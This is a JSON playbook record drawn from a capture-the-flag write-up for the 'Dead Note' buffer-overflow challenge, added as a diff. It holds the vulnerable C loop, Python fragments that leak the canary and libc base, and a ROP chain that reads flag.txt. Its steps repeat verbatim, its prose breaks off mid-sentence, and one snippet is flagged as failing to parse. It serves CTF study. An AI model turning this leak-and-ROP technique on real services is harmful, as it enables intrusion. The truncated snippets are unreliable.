@@ -1,0 +1,276 @@
+{
+  "id": "hax1ng-bcs-ctf-2026-43937caa6641",
+  "technique_id": "TECH-82082F2440B90FB5",
+  "name": "Dead Note",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "Bcs CTF 2026",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https",
+    "docker"
+  ],
+  "technologies": [
+    "Python",
+    "Docker"
+  ],
+  "description": "Cold storage for the dead internet. Every memo is frozen read only, and the viewer spawns a fresh worker to thaw each page — a torn page only ever costs a worker, never the vault. That is just how cold storage works. Nothing can go wrong. nc CHALLENGE_HOST PORT A memo-keeping service. You can write a memo and read one back. When you read a memo, the program fork()s a fresh worker to display it, on the theory that a crash in a bad memo only kills the worker and leaves the main \"vault\" running. That design choice is the whole joke of this challenge — and the reason the exploit is a one-shot.",
+  "concept": "Reproduce the documented solution for Dead Note and recover the flag.",
+  "objective": "Reproduce the documented solution for Dead Note and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "The bug: a memo bigger than the viewing buffer",
+    "Exploitation",
+    "Exploitation (command 2)",
+    "Exploitation (command 3)"
+  ],
+  "flag_method": {
+    "method": "Running the finished exploit: Locally it only prints the placeholder <REDACTED_FLAG>. Against the challenge server the puts(bss_flag) at the end of the chain prints the real one:",
+    "location": "Flag Retrieval",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [
+    "Forking to \"contain\" crashes is a false sense of safety. Every worker here inherited the parent's canary and ASLR layout, so a crash cost the attacker nothing and the secrets never rotated — perfect conditions for a one-shot leak + overflow.",
+    "Uninitialized stack memory is a leak primitive. The fixed-size fwrite over a barely-initialized buffer handed us both the libc base and a live canary copy, no brute force required.",
+    "Seccomp blocking open doesn't block openat — and glibc's open() wrapper calls openat, so ORW still works when a shell is forbidden. Always check *which syscall* a filter blocks, not which libc function.",
+    "Call through the binary's PLT when the remote libc might differ. Gadget offsets can hold while symbol offsets shift across Ubuntu security updates; the PLT keeps your function calls correct.",
+    "Watch for red-herring labels (system() @ ... was actually rogue_filter) and baked-in fake flags. Verify what an address *is*, don't trust what it's called."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "hax1ng/bcs-ctf-2026",
+    "url": "https://github.com/hax1ng/bcs-ctf-2026/blob/0fa033bed8311d2d33e6f1ba4046f641ceefeefe/pwn/dead-note/README.md",
+    "author": "hax1ng",
+    "license": "not stated",
+    "path": "pwn/dead-note/README.md",
+    "commit": "0fa033bed8311d2d33e6f1ba4046f641ceefeefe",
+    "retrieved_at": "2026-11-25T15:25:39.242088+00:00",
+    "content_sha256": "e2b5e09a637d051d9b3aa7b65aad4024601afc9f5f2e39cf443109a64df3cd17",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "0085337b71a704538be034991e37694d4725cba401009f1d26be699ef6868cfb",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 4,
+      "passed": 3,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax (<step-2>, line 2)"
+        }
+      ]
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/hax1ng/bcs-ctf-2026/blob/0fa033bed8311d2d33e6f1ba4046f641ceefeefe/pwn/dead-note/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hax1ng/bcs-ctf-2026/blob/0fa033bed8311d2d33e6f1ba4046f641ceefeefe/pwn/dead-note/README.md"
+  ],
+  "source_repository": "hax1ng/bcs-ctf-2026",
+  "author": "hax1ng",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/4 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T15:25:39.242197+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/4 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Dead Note",
+      "buffer_overflow",
+      "Bcs CTF 2026"
+    ],
+    "services": [
+      "https",
+      "docker"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "the-bug-a-memo-bigger-than-the-viewing-buffer",
+      "phase": "analysis",
+      "title": "The bug: a memo bigger than the viewing buffer",
+      "action": "write_memo() lets you store a memo of up to 0x280 (640) bytes. read_memo() — which runs in the forked worker — copies the memo into a stack buffer and then writes a fixed 256 bytes to stdout, roughly: The copy never stops at the end of page. The buffer sits at rbp-0x110, and the stack canary sits only 0x108 bytes later. A 640-byte memo sails straight past the canary, the saved frame pointer, and the saved return address. Classic stack buffer overflow — we just need to get past the canary without",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "char page[/* stack */];                 // page is at rbp-0x110\nfor (size_t i = 0; i < memo_size; i++)  // no bound check!\n    page[i] = memo[i];\nfwrite(page, 1, 0x100, stdout);",
+      "language": "c",
+      "tool": "",
+      "expected": "return address.",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "Full exploit: solve.py. It runs either against a local Ubuntu 22.04 Docker container (using the bundled challenge/libc.so.6) or the remote service. 1. Defeat ASLR and the gate. Parse the PIE base from the banner, solve the token, send the answer: 2. Leak libc + canary. Write a 1-byte memo, read it back, pull the two values out of the 256-byte dump: 3. Build the ROP chain. We set arguments with libc gadgets and call the actual functions through the binary's PLT: The opened file lands on fd 3 (the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "pie = int(re.search(rb\"system\\(\\) @ (0x[0-9a-f]+)\", gate).group(1), 16) - 0x12b9\ntoken = <REDACTED_SECRET>                       # 64 hex chars\nanswer = bytes(c ^ (i * 13 & 0xff) ^ 0xa5 for i, c in enumerate(token))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag Retrieval",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation (command 2)",
+      "action": "Full exploit: solve.py. It runs either against a local Ubuntu 22.04 Docker container (using the bundled challenge/libc.so.6) or the remote service. 1. Defeat ASLR and the gate. Parse the PIE base from the banner, solve the token, send the answer: 2. Leak libc + canary. Write a 1-byte memo, read it back, pull the two values out of the 256-byte dump: 3. Build the ROP chain. We set arguments with libc gadgets and call the actual functions through the binary's PLT: The opened file lands on fd 3 (the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "write_memo(tube, menu, b\"A\")\nleak   = read_memo(tube, menu)\ncanary = u64(leak[0xe8:0xf0])\nlibc   = u64(leak[0xb8:0xc0]) - 0x43654          # atoi+0x14 → libc base",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag Retrieval",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-3",
+      "phase": "exploitation",
+      "title": "Exploitation (command 3)",
+      "action": "Full exploit: solve.py. It runs either against a local Ubuntu 22.04 Docker container (using the bundled challenge/libc.so.6) or the remote service. 1. Defeat ASLR and the gate. Parse the PIE base from the banner, solve the token, send the answer: 2. Leak libc + canary. Write a 1-byte memo, read it back, pull the two values out of the 256-byte dump: 3. Build the ROP chain. We set arguments with libc gadgets and call the actual functions through the binary's PLT: The opened file lands on fd 3 (the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "pop_rdi     = libc + 0x2a3e5\npop_rsi     = libc + 0x2be51\npop_rdx_rbx = libc + 0x90469\nbss_path = pie + 0x4200      # scratch for the filename\nbss_flag = pie + 0x4300      # scratch for the flag text\n\ndef call3(addr, a, b, c):    # set rdi/rsi/rdx then jump to addr\n    return b\"\".join(map(p64, (pop_rdi, a, pop_rsi, b, pop_rdx_rbx, c, 0, addr)))\n\nrop  = call3(pie + 0x10f0, 0, bss_path, 9)       # read(0, path, 9)   -> we send \"flag.txt\\0\"\nrop += call3(pie + 0x1160, bss_path, 0, 0)       # open(path, 0)      -> really SYS_openat\nrop += call3(pie + 0x10f0, 3, bss_flag, 0x100)   # read(fd=3, buf, 256)\nrop += call3(pie + 0x1080, bss_flag, 0, 0)       # puts(buf)\nrop += p64(pie + 0x12b9)                          # clean worker exit",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag Retrieval",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag-retrieval",
+      "phase": "flag_recovery",
+      "title": "Flag Retrieval",
+      "action": "Running the finished exploit: Locally it only prints the placeholder <REDACTED_FLAG>. Against the challenge server the puts(bss_flag) at the end of the chain prints the real one:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve.py                                         # local Docker test\npython3 solve.py --remote --host CHALLENGE_HOST --port PORT",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "the-bug-a-memo-bigger-than-the-viewing-buffer",
+      "phase": "analysis",
+      "title": "The bug: a memo bigger than the viewing buffer",
+      "action": "write_memo() lets you store a memo of up to 0x280 (640) bytes. read_memo() — which runs in the forked worker — copies the memo into a stack buffer and then writes a fixed 256 bytes to stdout, roughly: The copy never stops at the end of page. The buffer sits at rbp-0x110, and the stack canary sits only 0x108 bytes later. A 640-byte memo sails straight past the canary, the saved frame pointer, and the saved return address. Classic stack buffer overflow — we just need to get past the canary without",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "char page[/* stack */];                 // page is at rbp-0x110\nfor (size_t i = 0; i < memo_size; i++)  // no bound check!\n    page[i] = memo[i];\nfwrite(page, 1, 0x100, stdout);",
+      "language": "c",
+      "tool": "",
+      "expected": "return address.",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "Full exploit: solve.py. It runs either against a local Ubuntu 22.04 Docker container (using the bundled challenge/libc.so.6) or the remote service. 1. Defeat ASLR and the gate. Parse the PIE base from the banner, solve the token, send the answer: 2. Leak libc + canary. Write a 1-byte memo, read it back, pull the two values out of the 256-byte dump: 3. Build the ROP chain. We set arguments with libc gadgets and call the actual functions through the binary's PLT: The opened file lands on fd 3 (the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "pie = int(re.search(rb\"system\\(\\) @ (0x[0-9a-f]+)\", gate).group(1), 16) - 0x12b9\ntoken = <REDACTED_SECRET>                       # 64 hex chars\nanswer = bytes(c ^ (i * 13 & 0xff) ^ 0xa5 for i, c in enumerate(token))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag Retrieval",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation (command 2)",
+      "action": "Full exploit: solve.py. It runs either against a local Ubuntu 22.04 Docker container (using the bundled challenge/libc.so.6) or the remote service. 1. Defeat ASLR and the gate. Parse the PIE base from the banner, solve the token, send the answer: 2. Leak libc + canary. Write a 1-byte memo, read it back, pull the two values out of the 256-byte dump: 3. Build the ROP chain. We set arguments with libc gadgets and call the actual functions through the binary's PLT: The opened file lands on fd 3 (the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "write_memo(tube, menu, b\"A\")\nleak   = read_memo(tube, menu)\ncanary = u64(leak[0xe8:0xf0])\nlibc   = u64(leak[0xb8:0xc0]) - 0x43654          # atoi+0x14 → libc base",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag Retrieval",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-3",
+      "phase": "exploitation",
+      "title": "Exploitation (command 3)",
+      "action": "Full exploit: solve.py. It runs either against a local Ubuntu 22.04 Docker container (using the bundled challenge/libc.so.6) or the remote service. 1. Defeat ASLR and the gate. Parse the PIE base from the banner, solve the token, send the answer: 2. Leak libc + canary. Write a 1-byte memo, read it back, pull the two values out of the 256-byte dump: 3. Build the ROP chain. We set arguments with libc gadgets and call the actual functions through the binary's PLT: The opened file lands on fd 3 (the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "pop_rdi     = libc + 0x2a3e5\npop_rsi     = libc + 0x2be51\npop_rdx_rbx = libc + 0x90469\nbss_path = pie + 0x4200      # scratch for the filename\nbss_flag = pie + 0x4300      # scratch for the flag text\n\ndef call3(addr, a, b, c):    # set rdi/rsi/rdx then jump to addr\n    return b\"\".join(map(p64, (pop_rdi, a, pop_rsi, b, pop_rdx_rbx, c, 0, addr)))\n\nrop  = call3(pie + 0x10f0, 0, bss_path, 9)       # read(0, path, 9)   -> we send \"flag.txt\\0\"\nrop += call3(pie + 0x1160, bss_path, 0, 0)       # open(path, 0)      -> really SYS_openat\nrop += call3(pie + 0x10f0, 3, bss_flag, 0x100)   # read(fd=3, buf, 256)\nrop += call3(pie + 0x1080, bss_flag, 0, 0)       # puts(buf)\nrop += p64(pie + 0x12b9)                          # clean worker exit",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag Retrieval",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag-retrieval",
+      "phase": "flag_recovery",
+      "title": "Flag Retrieval",
+      "action": "Running the finished exploit: Locally it only prints the placeholder <REDACTED_FLAG>. Against the challenge server the puts(bss_flag) at the end of the chain prints the real one:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve.py                                         # local Docker test\npython3 solve.py --remote --host CHALLENGE_HOST --port PORT",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "file",
+    "docker"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T15:25:39.306244+00:00",
+  "updated_at": "2026-11-26T14:18:20.663750+00:00"
+}
